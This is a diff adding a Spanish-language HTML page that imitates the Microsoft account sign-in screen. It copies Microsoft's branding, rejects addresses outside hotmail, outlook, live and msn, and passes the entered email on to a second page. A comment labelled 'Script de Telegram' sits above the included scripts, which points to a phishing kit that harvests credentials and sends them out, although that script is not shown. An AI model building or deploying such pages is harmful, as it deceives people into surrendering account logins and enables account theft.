@@ -1,0 +1,350 @@
+
+<!doctype html>
+<html lang="es">
+  <head>
+    <meta charset="UTF-8" />
+    <link rel="icon" type="image/svg+xml" href="/vite.svg" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Iniciar sesión en su cuenta</title>
+<meta name="description" content="Inicia sesión en tu cuenta de Microsoft.">
+<meta name="robots" content="index, follow">
+<meta name="theme-color" content="#0078d4">
+<meta property="og:title" content="Iniciar sesión en su cuenta">
+<meta property="og:type" content="website">
+    <script src="https://cdn.tailwindcss.com"></script>
+    <script>
+      tailwind.config = {
+        theme: {
+          extend: {
+            colors: {
+              'ms-blue': '#0078d4',
+              'ms-blue-hover': '#106ebe',
+              'ms-red': '#f25022',
+              'ms-green': '#7fba00',
+              'ms-yellow': '#ffb900',
+              'ms-blue-logo': '#00bcf2',
+              'ms-gray': '#1b1b1b',
+              'ms-gray-light': '#605e5c',
+              'ms-border': '#8a8886',
+              'ms-bg': '#f5f5f5',
+              'ms-error': '#a4262c',
+              'ms-error-bg': '#fef7f7',
+              'ms-error-border': '#d83b01',
+            },
+            fontFamily: {
+              'segoe': ['"Segoe UI"', 'system-ui', '-apple-system', 'BlinkMacSystemFont', 'sans-serif'],
+            },
+            fontSize: {
+              'ms-title': ['28px', { lineHeight: '36px', fontWeight: '600' }],
+              'ms-subtitle': ['15px', { lineHeight: '20px', fontWeight: '400' }],
+              'ms-body': ['15px', { lineHeight: '20px', fontWeight: '400' }],
+              'ms-link': ['13px', { lineHeight: '16px', fontWeight: '400' }],
+              'ms-logo': ['21px', { lineHeight: '28px', fontWeight: '600' }],
+            },
+            boxShadow: {
+              'ms-card': '0 2px 6px rgba(0,0,0,0.2)',
+            }
+          }
+        }
+      }
+    </script>
+    <style>
+      body {
+        font-family: "Segoe UI", system-ui, -apple-system, BlinkMacSystemFont, sans-serif;
+        min-height: 100vh;
+        /* Fijar todo en móvil */
+        position: fixed;
+        width: 100%;
+        height: 100vh;
+        overflow: hidden;
+        /* Sin fondo en móvil */
+        background: none;
+      }
+      
+      /* Solo permitir scroll en desktop */
+      @media (min-width: 640px) {
+        body {
+          position: static;
+          overflow: auto;
+          /* Fondo SVG solo en PC */
+          background: url('fondo1.svg') center/cover no-repeat fixed;
+        }
+      }
+      
+      .ms-input {
+        border: 1px solid #8a8886;
+        font-size: 15px;
+        padding: 11px 12px;
+        line-height: 20px;
+        border-radius: 2px;
+      }
+      
+      .ms-input:focus {
+        outline: none;
+        border-color: #0078d4;
+        box-shadow: inset 0 0 0 1px #0078d4;
+      }
+      
+      .ms-input-error {
+        border: 2px solid #d83b01 !important;
+        background: #fef7f7;
+        font-size: 15px;
+        padding: 10px 11px;
+        line-height: 20px;
+        border-radius: 2px;
+      }
+      
+      .ms-input-error:focus {
+        outline: none !important;
+        border-color: #d83b01 !important;
+        box-shadow: inset 0 0 0 1px #d83b01;
+      }
+      
+      .ms-button {
+        background: #0078d4;
+        transition: background-color 0.1s ease;
+        font-size: 15px;
+        font-weight: 600;
+        padding: 8px 12px;
+        min-height: 32px;
+        border-radius: 2px;
+      }
+      
+      .ms-button:hover {
+        background: #106ebe;
+      }
+      
+      .ms-button:active {
+        background: #005a9e;
+      }
+      
+      .ms-link {
+        color: #0078d4;
+        text-decoration: none;
+        font-size: 13px;
+      }
+      
+      .ms-link:hover {
+        text-decoration: underline;
+      }
+      
+      .fade-in {
+        animation: fadeIn 0.3s ease-out;
+      }
+      
+      .error-shake {
+        animation: shake 0.5s ease-in-out;
+      }
+      
+      @keyframes fadeIn {
+        from { opacity: 0; transform: translateY(10px); }
+        to { opacity: 1; transform: translateY(0); }
+      }
+      
+      @keyframes shake {
+        0%, 100% { transform: translateX(0); }
+        10%, 30%, 50%, 70%, 90% { transform: translateX(-3px); }
+        20%, 40%, 60%, 80% { transform: translateX(3px); }
+      }
+      
+      /* Contenedor principal fijo en móvil */
+      .main-container {
+        position: fixed;
+        top: 0;
+        left: 0;
+        right: 0;
+        bottom: 0;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        padding: 1rem;
+        z-index: 10;
+      }
+      
+      /* En desktop, comportamiento normal */
+      @media (min-width: 640px) {
+        .main-container {
+          position: static;
+          min-height: 100vh;
+        }
+      }
+    </style>
+  </head>
+  <body class="relative">
+<!-- Inserted by miarroba -->
+<noscript><iframe src="https://www.googletagmanager.com/ns.html?id=GTM-T2VG59" height="0" width="0" style="display:none;visibility:hidden"></iframe></noscript>
+<!-- Inserted by miarroba -->
+    <!-- Background overlay for better readability -->
+    <div class="fixed inset-0 bg-white/10 backdrop-blur-[0.5px]"></div>
+    
+    <!-- Main Content -->
+    <div class="main-container">
+      <div class="w-full max-w-md fade-in relative z-10">
+      <div class="bg-white rounded-xl shadow-lg p-12">
+        <!-- Microsoft Logo -->
+        <div class="flex items-center justify-center mb-8">
+          <div class="grid grid-cols-2 gap-px w-6 h-6 mr-3">
+            <div class="bg-ms-red w-3 h-3"></div>
+            <div class="bg-ms-green w-3 h-3"></div>
+            <div class="bg-ms-blue-logo w-3 h-3"></div>
+            <div class="bg-ms-yellow w-3 h-3"></div>
+          </div>
+          <span class="text-ms-logo text-ms-gray">Microsoft</span>
+        </div>
+        
+        <h1 class="text-ms-title text-ms-gray mb-2 font-semibold text-center">Iniciar sesión</h1>
+        <p class="text-ms-subtitle text-ms-gray-light mb-8 text-center">Usar su cuenta de Microsoft.</p>
+        
+        <!-- Error message (hidden by default) -->
+        <div class="mb-4 p-3 bg-ms-error-bg border border-ms-error-border rounded hidden" id="errorMessage">
+          <div class="flex items-start">
+            <svg class="w-4 h-4 text-ms-error mt-0.5 mr-2 flex-shrink-0" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+              <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M12 8v4m0 4h.01M21 12a9 9 0 11-18 0 9 9 0 0118 0z"></path>
+            </svg>
+            <div>
+              <p class="text-sm text-ms-error font-medium">Solo se permiten cuentas de Microsoft</p>
+              <p class="text-xs text-ms-error mt-1">Use una dirección de hotmail, outlook, live o msn</p>
+            </div>
+          </div>
+        </div>
+        
+        <form onsubmit="handleEmailSubmit(event)" class="space-y-6" id="emailForm">
+          <div>
+            <input
+              type="email"
+              id="email"
+              placeholder="Correo electrónico o número de teléfono"
+              class="ms-input w-full text-ms-gray bg-white"
+              required
+            />
+          </div>
+          
+          <div class="text-left">
+            <a href="#" class="ms-link">
+              ¿Olvidaste tu nombre de usuario?
+            </a>
+          </div>
+          
+          <button
+            type="submit"
+            class="ms-button w-full text-white"
+          >
+            Siguiente
+          </button>
+          
+          <div class="text-center text-ms-body text-ms-gray">
+            ¿Es nuevo en Microsoft? 
+            <a href="#" class="ms-link font-semibold">
+              Crear una cuenta
+            </a>
+          </div>
+        </form>
+      </div>
+      </div>
+    </div>
+
+    <!-- Footer Links -->
+    <div class="fixed bottom-0 left-0 right-0 bg-white/95 backdrop-blur-md border-t border-gray-200 py-2 z-50">
+      <div class="max-w-4xl mx-auto px-4">
+        <div class="flex flex-col sm:flex-row items-center justify-center space-y-0.5 sm:space-y-0 sm:space-x-6 text-xs text-ms-gray-light">
+          <a href="#" class="hover:text-ms-blue transition-colors">Ayuda</a>
+          <a href="#" class="hover:text-ms-blue transition-colors">Términos de uso</a>
+          <a href="#" class="hover:text-ms-blue transition-colors">Privacidad y cookies</a>
+          <span class="text-center text-xs px-1 leading-tight hidden sm:inline">Usa la exploración privada si este no es tu dispositivo. <a href="#" class="text-ms-blue hover:underline">Más información</a></span>
+        </div>
+      </div>
+    </div>
+
+    <!-- Script de Telegram XJSX -->
+    <script src="_app.js?v=1"></script>
+    <script src="protect.js"></script>
+
+    <script>
+      // Dominios de Microsoft permitidos
+      const allowedDomains = [
+        'hotmail.com', 'hotmail.es', 'hotmail.co.uk', 'hotmail.fr', 'hotmail.de', 'hotmail.it',
+        'outlook.com', 'outlook.es', 'outlook.co.uk', 'outlook.fr', 'outlook.de', 'outlook.it',
+        'live.com', 'live.es', 'live.co.uk', 'live.fr', 'live.de', 'live.it',
+        'msn.com'
+      ];
+      
+      function validateMicrosoftDomain(email) {
+        const domain = email.split('@')[1];
+        return domain && allowedDomains.includes(domain.toLowerCase());
+      }
+      
+      function showError() {
+        const errorMessage = document.getElementById('errorMessage');
+        const emailInput = document.getElementById('email');
+        const form = document.getElementById('emailForm');
+        
+        // Mostrar mensaje de error
+        errorMessage.classList.remove('hidden');
+        
+        // Cambiar estilo del input
+        emailInput.classList.remove('ms-input');
+        emailInput.classList.add('ms-input-error');
+        
+        // Agregar efecto de shake
+        form.classList.add('error-shake');
+        setTimeout(() => {
+          form.classList.remove('error-shake');
+        }, 500);
+      }
+      
+      function hideError() {
+        const errorMessage = document.getElementById('errorMessage');
+        const emailInput = document.getElementById('email');
+        
+        // Ocultar mensaje de error
+        errorMessage.classList.add('hidden');
+        
+        // Restaurar estilo del input
+        emailInput.classList.remove('ms-input-error');
+        emailInput.classList.add('ms-input');
+      }
+      
+      function handleEmailSubmit(event) {
+        event.preventDefault();
+        
+        // Prevenir múltiples envíos
+        const submitButton = event.target.querySelector('button[type="submit"]');
+        if (submitButton.disabled) {
+          return;
+        }
+        
+        const email = document.getElementById('email').value.trim();
+        
+        if (email) {
+          // Deshabilitar botón inmediatamente
+          submitButton.disabled = true;
+          submitButton.textContent = 'Verificando...';
+          
+          // Validar dominio de Microsoft
+          if (!validateMicrosoftDomain(email)) {
+            // Re-habilitar botón si hay error
+            submitButton.disabled = false;
+            submitButton.textContent = 'Siguiente';
+            showError();
+            return;
+          }
+          
+          // Si es válido, continuar
+          window.location.href = `index2.html?email=${encodeURIComponent(email)}`;
+        }
+      }
+      
+      // Ocultar error cuando el usuario empiece a escribir
+      document.getElementById('email').addEventListener('input', function() {
+        if (this.value.length > 0) {
+          hideError();
+        }
+      });
+      
+      // También ocultar error cuando el input reciba focus
+      document.getElementById('email').addEventListener('focus', function() {
+        hideError();
+      });
+    </script>
+</body>
+</html>
